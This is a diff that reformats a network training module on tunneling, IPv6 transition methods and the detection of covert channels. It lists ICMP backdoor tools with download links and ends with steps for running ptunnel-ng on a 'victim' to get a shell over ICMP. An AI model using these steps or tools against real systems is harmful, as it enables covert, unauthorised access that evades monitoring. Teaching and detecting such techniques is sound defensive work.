@@ -1,32 +1,15 @@
-4.0 Outcomes
-Describe the principles and methods of tunneling network traffic
-
-Analyze traffic to locate covert channels
-
-Understand SSH forward and revers tunnels
-
-Analyze network tunneling diagrams
-
-Perform SSH Local, Dynamic, and Remote Port Forwarding
-
-Using a basic network, write up the commands that allow SSH port forwarding
-
-Check on Learning
-
-Activities
+# 4.0 Outcomes
+- Describe the principles and methods of tunneling network traffic
+  - Analyze traffic to locate covert channels
+  - Understand SSH forward and revers tunnels
+  - Analyze network tunneling diagrams
+- Perform SSH Local, Dynamic, and Remote Port Forwarding
+  - Using a basic network, write up the commands that allow SSH port forwarding
+- Check on Learning
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.1 Tunneling
+---
+## 4.1 Tunneling
 Tunneling is the process of encapsulating one network protocol within another network protocol, allowing data from one network to be transmitted over another network transparently.
 
 Redirection refers to the process of changing the destination of data from one source to another. It allows data streams (such as input/output streams) to be redirected from their default sources or destinations to alternative locations.
@@ -34,143 +17,70 @@ Redirection refers to the process of changing the destination of data from one s
 The terms tunneling and redirection are sometimes used interchangeably but they are different. However, both are used to control how data is forwarded in the network. In this context, when referring to redirection we mean port forwarding. Port forwarding is much simpler than tunneling.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.1.1 Overview of tunneling
+---
+### 4.1.1 Overview of tunneling
 Tunneling encapsulates a protocol inside another protocol. Tunnels must have endpoints which are devices or software that properly encapsulate packets to pass into the tunnel and to reverse the encapsulation process for traffic exiting the tunnel. There are many uses for tunneling.
-
-The simplest use case is to pass a protocol across a network that doesnot support that protocol, in other words, using your tools on a foreign machine that does not have them.
-
-For example, passing an IPv6 packet across an IPv4 network or vice versa. Another use is for privacy.
-
-A tunnel can use encryption to securely move traffic across an insecure network like the internet.
-
-A third use would be to obfuscate the true origin of a packets when using a VPN tunnel.
+- The simplest use case is to pass a protocol across a network that doesnot support that protocol, in other words, using your tools on a foreign machine that does not have them.
+  - For example, passing an IPv6 packet across an IPv4 network or vice versa. Another use is for privacy.
+- A tunnel can use encryption to securely move traffic across an insecure network like the internet.
+- A third use would be to obfuscate the true origin of a packets when using a VPN tunnel.
 
 Virtual private networks (VPN) can be configured to use the layer 2 tunneling protocol (L2TP). This encapsulates the entire Ethernet frame and passes it over a tunnel so that a remote machine can act as if it were physically on the same remote LAN. The world is still in the transition phase of moving from IPv4 to IPv6. Most modern-day NICs come with the ability to use IPv6. An IPv6 to IPv4 transition technology is needed when the traffic must cross an IPv4 network when travelling from start point to endpoint.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.1.2 Overview of IPv6 tunneling over an IPv4 network
+---
+### 4.1.2 Overview of IPv6 tunneling over an IPv4 network
 RFC 3056
+- Permits 2 or more IPv6 networks to communicate over an IPv4 backbone by encapsulating the IPv6 packets into a carrier IPv4 packet that can traverse the backbone network.
+- The boundary device will encapsulate the IPv6 traffic into a IPv4 packet and use itself as the source IP address. The destination IP address will be the public facing IP of the remote boundary device connected to the target IPv6 network.
+- By default, the payload is not encrypted, but just encapsulated with the packet-type that can move throughout the network. However, encryption protocols such as IPSEC can be utilized.
 
-Permits 2 or more IPv6 networks to communicate over an IPv4 backbone by encapsulating the IPv6 packets into a carrier IPv4 packet that can traverse the backbone network.
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/6b7871f4-82c1-4635-acbc-842c12bfdd52)
 
-The boundary device will encapsulate the IPv6 traffic into a IPv4 packet and use itself as the source IP address. The destination IP address will be the public facing IP of the remote boundary device connected to the target IPv6 network.
-
-By default, the payload is not encrypted, but just encapsulated with the packet-type that can move throughout the network. However, encryption protocols such as IPSEC can be utilized.
-
-6to4
-
-
-
-Vulnerabilities:
-
-Traffic Tunneling: These technologies are primarily used to facilitate the transition from IPv4 to IPv6 by enabling IPv6 communication over IPv4 networks. Attackers might abuse 6to4 or 6in4 tunnels to bypass network filtering or monitoring systems. They could tunnel traffic through these mechanisms to evade detection or disguise the nature of their activities.
-
-Tunneling Malware and Attacks: Since 6to4 and 6in4 encapsulate IPv6 packets within IPv4 packets, attackers could potentially use these tunnels to bypass IPv4-based security measures and launch attacks that might go undetected. Malicious actors could exploit vulnerabilities in IPv6 implementations or use these tunnels to conceal the origin of attacks.
+- Vulnerabilities:
+  - Traffic Tunneling: These technologies are primarily used to facilitate the transition from IPv4 to IPv6 by enabling IPv6 communication over IPv4 networks. Attackers might abuse 6to4 or 6in4 tunnels to bypass network filtering or monitoring systems. They could tunnel traffic through these mechanisms to evade detection or disguise the nature of their activities.
+  - Tunneling Malware and Attacks: Since 6to4 and 6in4 encapsulate IPv6 packets within IPv4 packets, attackers could potentially use these tunnels to bypass IPv4-based security measures and launch attacks that might go undetected. Malicious actors could exploit vulnerabilities in IPv6 implementations or use these tunnels to conceal the origin of attacks.
 
 
+---
+### 4.1.3 Methods used
+- Dual Stack (https://en.wikipedia.org/wiki/IPv6#Transition_mechanisms)
+  - a "dual-stack" refers to the capability of supporting both IPv4 (Internet Protocol version 4) and IPv6 (Internet Protocol version 6) simultaneously on a network infrastructure or device.
+  - Configure an IPv4 and an IPv6 address on all devices.
+  - Does not work when remote devices only run one address but the pathways support the other addressing.
+- 6in4 - Tunnel IPv6 traffic in an IPv4 Generic Routing Encapsulation (GRE) tunnel (https://en.wikipedia.org/wiki/6in4)
+  - 6in4 is a method of encapsulating IPv6 packets within IPv4 packets, allowing IPv6 traffic to be transmitted over IPv4 networks.
+  - 6in4 tunneling requires manual configuration of tunnel endpoints, typically referred to as tunnel endpoints or tunnel brokers.
+  - Uses GRE
+  - Simple and deterministic
+  - No need for IPv6 anycast broadcasting
+  - Needs to be manually configured
+  - Uses IP protocol 41 (https://simple.wikipedia.org/wiki/Protocol_41) as the underlying protocol to signify that IPv6 is encapsulated.
+- 6to4 - Internet transition mechanism for migrating from Internet Protocol version 4 (IPv4) to version 6 (IPv6) and a system that allows IPv6 packets to be transmitted over an IPv4 network (generally the IPv4 Internet) without the need to configure explicit tunnels. Special relay servers are also in place that allow 6to4 networks to communicate with native IPv6 networks. (https://en.wikipedia.org/wiki/6to4)
+  - 6to4 encapsulates IPv6 packets within IPv4 packets using a special addressing format for transmission over IPv4 networks.
+    - The format is typically represented as 2002:IPv4_address::/48, where IPv4_address is the IPv4 address of the tunnel endpoint.
+    - For example, if the IPv4 address of the tunnel endpoint is 192.0.2.1, the corresponding 6to4 IPv6 prefix would be 2002:c000:0201::/48.
+  - 6to4 tunnel endpoints are automatically configured based on the IPv4 address of the endpoint.
+  - Self optimizes
+  - Good option for mobile devices
+  - Can be harder to debug than 6in4
+  - Only supports IPv4 public to IPv4 public address to encapsulate the IPv6 traffic within. In other words, no private IP addresses and no NAT or PAT supported.
+  - Intended for use only while the internet does not have IPv6 support. For now, much of the internet does not support IPv6
+  - Also uses IP protocol 41 (https://simple.wikipedia.org/wiki/Protocol_41).
+- 4in6 - Similar to 6to4 except the encapsulation is reversed.
+  - 4in6 tunneling is a method used to enable IPv4 connectivity over IPv6 networks.
+  - IPv6 will have the 4 as the next header to identify IPv4 is encapsulated.
 
-References:
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/648dc847-1a4f-474e-a62c-37d79463840b)
 
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.1.3 Methods used
-Dual Stack (https://en.wikipedia.org/wiki/IPv6#Transition_mechanisms)
-
-a "dual-stack" refers to the capability of supporting both IPv4 (Internet Protocol version 4) and IPv6 (Internet Protocol version 6) simultaneously on a network infrastructure or device.
-
-Configure an IPv4 and an IPv6 address on all devices.
-
-Does not work when remote devices only run one address but the pathways support the other addressing.
-
-6in4 - Tunnel IPv6 traffic in an IPv4 Generic Routing Encapsulation (GRE) tunnel (https://en.wikipedia.org/wiki/6in4)
-
-6in4 is a method of encapsulating IPv6 packets within IPv4 packets, allowing IPv6 traffic to be transmitted over IPv4 networks.
-
-6in4 tunneling requires manual configuration of tunnel endpoints, typically referred to as tunnel endpoints or tunnel brokers.
-
-Uses GRE
-
-Simple and deterministic
-
-No need for IPv6 anycast broadcasting
-
-Needs to be manually configured
-
-Uses IP protocol 41 (https://simple.wikipedia.org/wiki/Protocol_41) as the underlying protocol to signify that IPv6 is encapsulated.
-
-6to4 - Internet transition mechanism for migrating from Internet Protocol version 4 (IPv4) to version 6 (IPv6) and a system that allows IPv6 packets to be transmitted over an IPv4 network (generally the IPv4 Internet) without the need to configure explicit tunnels. Special relay servers are also in place that allow 6to4 networks to communicate with native IPv6 networks. (https://en.wikipedia.org/wiki/6to4)
-
-6to4 encapsulates IPv6 packets within IPv4 packets using a special addressing format for transmission over IPv4 networks.
-
-The format is typically represented as 2002:IPv4_address::/48, where IPv4_address is the IPv4 address of the tunnel endpoint.
-
-For example, if the IPv4 address of the tunnel endpoint is 192.0.2.1, the corresponding 6to4 IPv6 prefix would be 2002:c000:0201::/48.
-
-6to4 tunnel endpoints are automatically configured based on the IPv4 address of the endpoint.
-
-Self optimizes
-
-Good option for mobile devices
-
-Can be harder to debug than 6in4
-
-Only supports IPv4 public to IPv4 public address to encapsulate the IPv6 traffic within. In other words, no private IP addresses and no NAT or PAT supported.
-
-Inteded for use only while the internet does not have IPv6 support. For now, much of the internet does not support IPv6
-
-Also uses IP protocol 41 (https://simple.wikipedia.org/wiki/Protocol_41).
-
-4in6 - Similar to 6to4 except the encapsulation is reversed.
-
-4in6 tunneling is a method used to enable IPv4 connectivity over IPv6 networks.
-
-IPv6 will have the 4 as the next header to identify IPv4 is encapsulated.
-
-6over4
+References:  
+https://packetlife.net/blog/2010/mar/15/6to4-ipv6-tunneling/  
+https://datatracker.ietf.org/doc/html/rfc3056  
+https://datatracker.ietf.org/doc/html/rfc4380  
 
 
-
-References:
-
-https://packetlife.net/blog/2010/mar/15/6to4-ipv6-tunneling/
-
-https://datatracker.ietf.org/doc/html/rfc3056
-
-https://datatracker.ietf.org/doc/html/rfc4380
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.1.4 Overview of Teredo Tunneling
+---
+### 4.1.4 Overview of Teredo Tunneling
 Teredo tunneling is a method used to enable IPv6 connectivity for devices located behind IPv4 NAT (Network Address Translation) devices or firewalls. It’s designed to facilitate IPv6 communication between IPv6-capable hosts over IPv4 networks, particularly in situations where native IPv6 connectivity is not available.
 
 Defined in [RFC 4380](https://datatracker.ietf.org/doc/html/rfc4380).
@@ -183,236 +93,114 @@ Teredo is a transition technology that gives full IPv6 connectivity for IPv6-cap
 
 Teredo operates using a platform independent tunneling protocol that provides IPv6 (Internet Protocol version 6) connectivity by encapsulating IPv6 datagram packets within IPv4 User Datagram Protocol (UDP) port 3544 packets. Teredo routes these datagrams on the IPv4 Internet and through NAT devices. Teredo nodes elsewhere on the IPv6 network (called Teredo relays) receive the packets, un-encapsulate them, and pass them on.
 
-Allows IPv4 clients to access IPv6 clients and use Teredo servers and relays as a bridge.
+- Allows IPv4 clients to access IPv6 clients and use Teredo servers and relays as a bridge.
+- Auto-configures itself
+- Can bypass most firewalls easier
+- Done by the host and not the routers
+- Allows the use of NAT using the same teredo address
+- Enabled by default in Windows
+- More complicated than other methods
+  - Requires a Teredo server and relay
+- Uses the 2001:0000::/32 prefix
+  - Appends Teredo’s IPv4 address for the remaining 32 bits
+- Teredo address structure
+  - 32 bit Prefix: 2001:0000:
+  - 32 bit Teredo Server IPv4 address: 65.54.227.120 = 4136:e378
+  - 16-bits for Flags
+  - 16-bits for Obfuscated UDP port: 40000 = 63bf
+    - This is the port number that the NAT maps to the Teredo client, with all bits inverted.
+  - 32-bits for Obfuscated Client public IPv4: 192.0.2.45 = 3fff:fdd2
+    - This is the public IPv4 address of the NAT with all bits inverted.
+  - The binary digits are inverted for obfuscation
+- Linux systems use the Miredo (https://en.wikipedia.org/wiki/Miredo)
+- Intended for interoperability use until all devices are converted to IPv6
 
-Auto-configures itself
-
-Can bypass most firewalls easier
-
-Done by the host and not the routers
-
-Allows the use of NAT using the same teredo address
-
-Enabled by default in Windows
-
-More complicated than other methods
-
-Requires a Teredo server and relay
-
-Uses the 2001:0000::/32 prefix
-
-Appends Teredo’s IPv4 address for the remaining 32 bits
-
-Teredo address structure
-
-32 bit Prefix: 2001:0000:
-
-32 bit Teredo Server IPv4 address: 65.54.227.120 = 4136:e378
-
-16-bits for Flags
-
-16-bits for Obfuscated UDP port: 40000 = 63bf
-
-This is the port number that the NAT maps to the Teredo client, with all bits inverted.
-
-32-bits for Obfuscated Client public IPv4: 192.0.2.45 = 3fff:fdd2
-
-This is the public IPv4 address of the NAT with all bits inverted.
-
-The binary digits are inverted for obfuscation
-
-Linux systems use the Miredo (https://en.wikipedia.org/wiki/Miredo)
-
-Intended for inter-operability use until all devices are converted to IPv6
-
-teredo
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/7eac6e12-d30c-4129-9736-48d65e92beda)
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.1.5 ISATAP
+---
+### 4.1.5 ISATAP
 Intra-Site Automatic Tunnel Addressing Protocol
 
 (https://en.wikipedia.org/wiki/ISATAP)
 
-Internal use only. Cannot be used for public communications over the internet.
+- Internal use only. Cannot be used for public communications over the internet.
+- Can be used over the internet for specific site-to-site communications.
+- Defined in [RFC 5214](https://datatracker.ietf.org/doc/html/rfc5214).
+- Routing:
+  - Relies on existing IPv4 routing infrastructure for forwarding encapsulated IPv6 packets.
+  - Routers within the IPv4 network must be configured to support ISATAP tunneling.
+- Intra-Site Communication:
+  - Primarily designed for communication within a site or organization.
+  - Facilitates IPv6 connectivity between devices within the same network.
+  - Enables devices to communicate using IPv6 protocols over an IPv4 infrastructure.
+- Automatic Addressing:
+  - Automatically assigns IPv6 addresses to devices participating in the ISATAP network.
+  - IPv6 addresses are derived from the underlying IPv4 addresses, ensuring compatibility.
+  - Generates a Link-Local address using its IPv4 address
+    - Uses FE80:: for the 64-bit prefix
+    - Uses 0000:5EFE as the first 32-bits in the 64-bit interface ID
+    - Converts the IPv4 address into HEX for the remaining 32-bit interface IP address
+    - `192.168.199.99` would create: `FE80:0000:5EFE:c0a8:c763`
+- Generates a global address in a similar fashion
+  - Will use the 64-bit prefix for the organization
+  - 64-bit interface ID will be generated the same as the link-local address above
 
-Can be used over the internet for specific site-to-site communications.
-
-Defined in [RFC 5214](https://datatracker.ietf.org/doc/html/rfc5214).
-
-Routing:
-
-Relies on existing IPv4 routing infrastructure for forwarding encapsulated IPv6 packets.
-
-Routers within the IPv4 network must be configured to support ISATAP tunneling.
-
-Intra-Site Communication:
-
-Primarily designed for communication within a site or organization.
-
-Facilitates IPv6 connectivity between devices within the same network.
-
-Enables devices to communicate using IPv6 protocols over an IPv4 infrastructure.
-
-Automatic Addressing:
-
-Automatically assigns IPv6 addresses to devices participating in the ISATAP network.
-
-IPv6 addresses are derived from the underlying IPv4 addresses, ensuring compatibility.
-
-Generates a Link-Local address using its IPv4 address
-
-Uses FE80:: for the 64-bit prefix
-
-Uses 0000:5EFE as the first 32-bits in the 64-bit interface ID
-
-Converts the IPv4 address into HEX for the remaining 32-bit interface IP address
-
-192.168.199.99 would create: FE80:0000:5EFE:c0a8:c763
-
-Generates a global address in a similar fashion
-
-Will use the 64-bit prefix for the organization
-
-64-bit interface ID will be generated the same as the link-local address above
-
-
-
-References:
-
+References:  
 https://datatracker.ietf.org/doc/html/rfc5214
-
 https://www.arin.net/vault/blog/2013/05/14/how-isatap-works-and-how-it-can-help-you-migrate-to-ipv6-2/
 
 
-
-Instructor Note
-Instructor Notes
-
-
-
-4.2 Overview of Covert Channels
+---
+## 4.2 Overview of Covert Channels
 Definition: The term ‘covert channel’, when applied to computer networks, describes a mechanism for sending information without the knowledge of the network administrator or other users. Depending on the context, it can also be defined as:
+1. a transmission channel that may be used to transfer data in a manner that violates security policy
+2. a means of communication via a protocol that is not normally intended to be used for communication
+3. a mechanism for sending and receiving information data between machines without alerting any firewalls and IDSs on the network
 
-a transmission channel that may be used to transfer data in a manner that violates security policy
-
-a means of communication via a protocol that is not normally inteded to be used for communication
-
-a mechanism for sending and receiving information data between machines without alerting any firewalls and IDSs on the network
-
-In other words, a covert channel is an evasion or attack technique that is used to transfer information in a secretive, unauthorized or illicit manner. A covert channel can be used to extract informations from or implant information into a network. Keep in mind here that this is not encryption. Often, data sent via covert channels (usual traffic) is plain text as encrypted traffic might trigger warning and attract the eyes of security professionals.
+In other words, a covert channel is an evasion or attack technique that is used to transfer information in a secretive, unauthorized or illicit manner. A covert channel can be used to extract information from or implant information into a network. Keep in mind here that this is not encryption. Often, data sent via covert channels (usual traffic) is plain text as encrypted traffic might trigger warning and attract the eyes of security professionals.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.2.1 How it works
+---
+### 4.2.1 How it works
 A Covert Channel is the digital equivalent of a briefcase with a secret compartment that a spy might use to slip sensitive documents past security guards into or out of a secure facility. An attacker might use Covert Channels to transmit sensitive infromation unobserved. They can do so by walking straight through network security measures and Intrusion Detection Systems/Intrusion Prevention Systems. Just as a spy can use that same secret compartment to conceal a weapon from security guards while entering a building, an attacker can use a covert channel to conceal a cyberweapon (AKA Malware) inside a packet that looks normal
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.2.2 Types of Covert Channels
-Storage Channels- Communicates by modifying a storage location, such as a hard drive. This is the most common type.
-
-Payload - Encapsulates a communication channel within another (more common) protocol that is not typically used for bi-directionally sharing data.
-
-header - Uses header fields that are not meant to store bits of data. This method is much slower than manipulating the payload, but because of that, it is often overlooked.
-
-IP Header:
-
-TOS (Type of Service) field, consisting of the DSCP and ECN
-
-IP ID field
-
-Flags and Fragmentation offset field.
-
-Additional Options added.
-
-TCP Header:
-
-Reserved field
-
-URG pointer field
-
-Additional Options added.
-
-Timing Channels - Performs operations that affect the 'real response time observed' by the receiver.
-
-Timing Channels data are encoded in inter-arrival times between consecutive packets based on modifying the transmission time of legitimate traffic.
-
-Typically, the modification of time takes place by delaying the transmitted packets on the senders side.
-
-A key aspect in covert timing channels is to find the threshold of packet delay that can accurately distinguish covert traffic from ligitimate traffic.
-
-Method can be less reliable over loger distances because inter-routing can affect timing.
+---
+### 4.2.2 Types of Covert Channels
+1. Storage Channels- Communicates by modifying a storage location, such as a hard drive. This is the most common type.
+- Payload - Encapsulates a communication channel within another (more common) protocol that is not typically used for bidirectionally sharing data.
+- header - Uses header fields that are not meant to store bits of data. This method is much slower than manipulating the payload, but because of that, it is often overlooked.
+  - IP Header:
+    - TOS (Type of Service) field, consisting of the DSCP and ECN
+    - IP ID field
+    - Flags and Fragmentation offset field.
+    - Additional Options added.
+  - TCP Header:
+    - Reserved field
+    - URG pointer field
+    - Additional Options added.
+2. Timing Channels - Performs operations that affect the 'real response time observed' by the receiver.
+  - Timing Channels data are encoded in inter-arrival times between consecutive packets based on modifying the transmission time of legitimate traffic.
+  - Typically, the modification of time takes place by delaying the transmitted packets on the senders side.
+  - A key aspect in covert timing channels is to find the threshold of packet delay that can accurately distinguish covert traffic from legitimate traffic.
+  - Method can be less reliable over longer distances because inter-routing can affect timing.
 
 The most common Storage types of Covert Channels are: ICMP DNS HTTP
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.3 Detecting Covert Channels
+---
+## 4.3 Detecting Covert Channels
 With tunneling and redirection, information can be moved from one system to another without either system being aware of each other. When transferring information from one system to another without the knowledge of the system owners, a covert channel is created. Understanding how covert channels are created helps to understand ways to detect them.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.3.1 Host Analysis
+---
+### 4.3.1 Host Analysis
 Detecting covert channels on a host requires knowledge of each applications expected behavior. Analysis of the host’s socket table can reveal when an application creates a connection. Monitoring the connections made by applications and knowing how and when applications should be communicating can help detect covert channels. This is another reason to keep an eye on your own system and get a reliable baseline for new systems that you are asked to work on
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.3.2 Network Analysis
+---
+### 4.3.2 Network Analysis
 Like Host Analysis to watch for covert channels, a good understanding of your network and the common network protocols being used is the key to detecting covert channels through your autonomous system. Being able to spot differences between your network baseline and what is unusual is a daunting task, but an essential one in order to find traffic that is using some form of obfuscation. Each networking protocol in your system will follow a pattern that can be recognized through a good baseline knowledge. Keep in mind the relationship for the client and server over the internet protocols.
 
 For example, usual HTTP traffic will be rather quick. Usually, a web client(browser) will send a GET request to a web server (website). The server will then respond with an acknowledgement and supply the web page that was asked for. These are most often short bursts of activity. However, that is not necessarily a red flag, when using .edu sites or a video viewer sites, a user can take considerable time.
@@ -420,38 +208,26 @@ For example, usual HTTP traffic will be rather quick. Usually, a web client(brow
 Another example is SSH. Some SSH sessions can remain established for days at a time or longer. This does not look threatening. Even multiple established SSH sessions using the same authentication to virtual machines and environments can be a normal occurance for your system. You may need to watch more for quick SSH sessions instead. A quick login and a large file transfer may indicate something worth looking into.
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.3.3 Detecting Covert channels with ICMP
+---
+### 4.3.3 Detecting Covert channels with ICMP
 ICMP is a rather straight forward protocol used to verify a connection between two hosts. With a simple echo request followed by an echo reply. If one side of the connection does not comply, this protocol cannot be used to covert channels. So before trying to use ICMP as the underlying protocol for covert channels, you would need to determine whether both directions can send receive ICMP.
 
 Using ICMP as the underlying protocol for covert channels looks at using the payload portion of the protocol for sending and receiving the data. This works well, but very slowly as there is not much payload space for sending and receiving commands or information to and from the hosts. On account of that, it can be common to see just 1 byte of data sent with the ICMP messages at a time. So look for many ICMP packets and put them together to detect an adversary using ICMP for covert channels.
 
-coverticmp
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/f7af6265-b550-453c-81ad-3faa86a6803e)
 
 Some possible ways to detect ICMP covert channels are:
 
-Size - Echo request packets are typically very small (up to about 64K). Although the size can be adjusted by the sender but the size should be the same in both directions. Keep in mind to look for lopsided ICMP conversations. However, some tools can standardize the size of packets to disguise this.
-
-Amount - Most of the time, ICMP messages are fairly steady in size and pace. When used as a covert channel, echo requests can appear "Bursty". Covert channels have to contend with unequal upload/download variences. For example, if ICMP is being used as the covert channel for http GET requests and then to download that webpage.
-
-Payloads - Echo requests have standardized ASCII payloads. Usually with consecutive numbers or letters. (Linux will often use 0123456789 in both echo request and recieve 0123456789 in the echo reply)(windows will often use 'abcdefg hi' in both requests and replys). However, with using the -p option for ping, arbitrary data can be manually placed into the payload.
-
-Unbalanced requests/replies - Normal ping operations have 1 echo request and 1 echo reply. However, when TCP is used within the ICMP covert channel, the balance may result in 1 echo request receiving many echo replies.
+- Size - Echo request packets are typically very small (up to about 64K). Although the size can be adjusted by the sender but the size should be the same in both directions. Keep in mind to look for lopsided ICMP conversations. However, some tools can standardize the size of packets to disguise this.
+- Amount - Most of the time, ICMP messages are fairly steady in size and pace. When used as a covert channel, echo requests can appear "Bursty". Covert channels have to contend with unequal upload/download variences. For example, if ICMP is being used as the covert channel for http GET requests and then to download that webpage.
+- Payloads - Echo requests have standardized ASCII payloads. Usually with consecutive numbers or letters. (Linux will often use 0123456789 in both echo request and recieve 0123456789 in the echo reply)(windows will often use 'abcdefg hi' in both requests and replys). However, with using the -p option for ping, arbitrary data can be manually placed into the payload.
+- Unbalanced requests/replies - Normal ping operations have 1 echo request and 1 echo reply. However, when TCP is used within the ICMP covert channel, the balance may result in 1 echo request receiving many echo replies.
 
 An example:
 
 ICMP traffic is usually small and easy to recognize as it is just request and reply, or request and cannnot be found. A typical pcap involving regular icmp traffic will look like:
 
-goodicmp
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/5a7068c1-36a9-4b98-8c2e-1860a1825e4c)
 
 If you notice in the above example, all the packets are relatively small. For a couple of the websites, there needed to have a quick DNS query to resolve URLs to IP addresses, but after that, a simple icmp echo request (type 8, code 0) was followed by an echo reply (type 0, code 0). If there had been an address that was not available, the echo request would have been followed by a 'destination unreachable' (type 3, code 0-15) and the reason why.
 
@@ -461,123 +237,71 @@ So, when analysis icmp messages for covert channels, you will need to watch for 
 
 Below is an example of ICMP used to hide malicious traffic within the regular ICMP messages.
 
-badicmp
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/ecf7e904-63b0-4a06-ad4c-2b583c75de5a)
 
 In the above example, there are only echo requests and echo replies being sent back and forth, however, within those legitimate packets, the data shows something that is not supposed to be there. If you look in the packet bytes section, you will see that someone is using the 'makefile' command and is making tcpcat within it. TCPCat is a linux-based tool that prints data from a remote host. Obviously, not regular ICMP traffic. It should not be allowed to do that.
 
 Later in the pcap, using ICMP, the commands to install drivers and send information to the client from the server are sent over the network using this same ICMP tunnel for Covert Communications
 
 Some useful tools to combat this and sniff it out are:
-
-ptunnel - A well developed and documented ICMP tunneling software which supports multiple concurrent connections and password authentication. Source will compile on Unix variants and Windows. (http://www.cs.uit.no/~daniels/PingTunnel/PingTunnel-0.71.tar.gz) (http://www.mit.edu/afs.new/sipb/user/golem/tmp/ptunnel-0.61.orig/web/)
-
-Loki - A venerable ICMP Backdoor program. Originally released in 1996 in the hacker magazine ‘Phrack’ (http://phrack.org/issues/49/6.html)
-
-007Shell - A tunneling package similar to Loki, which pads each packet in multiples of 64 bytes, making the tunnel appear more like legitimate traffic. (https://packetstormsecurity.com/files/15936/007shell.tgz.html)
-
-ICMP Backdoor - A rough-around-the-edges program which uses only ping reply packets. Because it doesn’t pad up short messages or divide large messages, some IDS systems can easily detect traffic from this back- door tool. Compiles in several versions of Unix. (http://packetstormsecurity.org/UNIX/penetration/rootkits) (https://github.com/droberson/icmp-backdoor)
-
-B0CK - A variant which uses IGMP multicast messages to improve on the work done by the authors of Loki and 007Shell. Also goes to the trouble of encoding the embedded address field for, arguably, additional covertness. (http://www.s0ftpj.org/bfi/bfi7.tar.gz)
-
-Hans - An IP (TCP) over ICMP solution. Employs TUN/TAP devices to permit it to operate reliably if the firewall prevents multiple echo replies per request. Compiled for Unix and iPhone platforms (http://code.gerade.org/hans/)
+- ptunnel - A well developed and documented ICMP tunneling software which supports multiple concurrent connections and password authentication. Source will compile on Unix variants and Windows. (http://www.cs.uit.no/~daniels/PingTunnel/PingTunnel-0.71.tar.gz) (http://www.mit.edu/afs.new/sipb/user/golem/tmp/ptunnel-0.61.orig/web/)
+- Loki - A venerable ICMP Backdoor program. Originally released in 1996 in the hacker magazine ‘Phrack’ (http://phrack.org/issues/49/6.html)
+- 007Shell - A tunneling package similar to Loki, which pads each packet in multiples of 64 bytes, making the tunnel appear more like legitimate traffic. (https://packetstormsecurity.com/files/15936/007shell.tgz.html)
+- ICMP Backdoor - A rough-around-the-edges program which uses only ping reply packets. Because it doesn’t pad up short messages or divide large messages, some IDS systems can easily detect traffic from this back- door tool. Compiles in several versions of Unix. (http://packetstormsecurity.org/UNIX/penetration/rootkits) (https://github.com/droberson/icmp-backdoor)
+- B0CK - A variant which uses IGMP multicast messages to improve on the work done by the authors of Loki and 007Shell. Also goes to the trouble of encoding the embedded address field for, arguably, additional covertness. (http://www.s0ftpj.org/bfi/bfi7.tar.gz)
+- Hans - An IP (TCP) over ICMP solution. Employs TUN/TAP devices to permit it to operate reliably if the firewall prevents multiple echo replies per request. Compiled for Unix and iPhone platforms (http://code.gerade.org/hans/)
 
 
-
-References:
-
-
-
-Instructor Note
-Instructor Notes.
-
-
-
-4.3.3.1 Setting up ICMP Covert Channels by using ptunnel-ng
-Installing ptunnel-ng
-
+---
+#### 4.3.3.1 Setting up ICMP Covert Channels by using ptunnel-ng
+Installing ptunnel-ng  
 *This has to be done on both the client and server machines.*
-The install requires a few components to be installed if they are not already.
 
-sudo apt-get install automake
+- The install requires a few components to be installed if they are not already.
+  - `sudo apt-get install automake`
+  - `sudo apt-get install gcc`
+  - Once that is done, clone the repo: `git clone https://github.com/lnslbrty/ptunnel-ng.git`
+  - Change into the directory: `cd ptunnel-ng`
+  - Now we need to create the binary: `sudo ./autogen.sh`
+  - We can then use ptunnel-ng by invoking it from the directory where we compiled the binary, or install it to make it globally usable.
+  - `sudo make install`
+- Starting the server / victim
+- In this example we will just have the victim running the server code so we can gain access to a shell on the victim over ICMP.
+- There are other ways to set the ICMP tunnel up so the victim can relay traffic for us, but we will just keep it simple.
+  - `sudo ptunnel-ng`
 
-sudo apt-get install gcc
+![image](https://github.com/ruppertaj/WOBC/assets/93789685/9c3220e7-5faf-4398-82c9-b38eb444e35e)
 
-Once that is done, clone the repo:
-
-git clone https://github.com/lnslbrty/ptunnel-ng.git
-
-Change into the directory:
-
-cd ptunnel-ng
-
-Now we need to create the binary:
-
-sudo ./autogen.sh
-
-We can then use ptunnel-ng by invoking it from the directory where we compiled the binary, or install it to make it globally usable.
-
-sudo make install
-
-Starting the server / victim
-
-In this example we will just have the victim running the server code so we can gain access to a shell on the victim over ICMP.
-
-There are other ways to set the ICMP tunnel up so the victim can relay traffic for us, but we will just keep it simple.
-
-sudo ptunnel-ng
-
-ptunnel server
-
-Starting the client
-
-Starting the client is a two step process, you will need two command shells.
+- Starting the client
+- Starting the client is a two step process, you will need two command shells.
 
 SHELL 1: Forwarder
+- The first command shell will setup a forwarder on your local machine. This forwarder can be used just like most ssh forwarders.
+  - `syntax: sudo ptunnel-ng -p[Server-IP/NAME] -l[local listening port number]`
+- The -p is the Fully Qualified Domain Name (FQDN) or IP address of the machine running the server.
+- The -l is the local port we wish to use to access the tunnel.
+  - `sudo ptunnel-ng -p 159.65.160.169 -l 4444`
+- In this case we are setting up our port 4444 to forward to 159.65.160.169.
 
-The first command shell will setup a forwarder on your local machine. This forwarder can be used just like most ssh forwarders.
-
-syntax: sudo ptunnel-ng -p[Server-IP/NAME] -l[local listening port number]
-
